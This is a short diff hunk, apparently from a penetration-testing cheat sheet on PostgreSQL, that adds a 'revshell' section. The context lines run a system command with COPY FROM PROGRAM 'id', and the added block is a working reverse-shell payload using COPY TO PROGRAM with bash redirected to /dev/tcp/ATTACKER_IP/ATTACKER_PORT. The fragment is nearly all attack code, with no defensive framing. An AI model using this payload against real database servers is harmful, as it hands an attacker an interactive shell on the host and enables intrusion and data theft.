@@ -18,3 +18,8 @@ COPY cmd_output FROM PROGRAM 'id';
 SELECT * FROM cmd_output;
 ```
 
+-Giving a revshell:
+```
+COPY (SELECT '') TO PROGRAM 'bash -c "bash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0>&1"';
+```
+
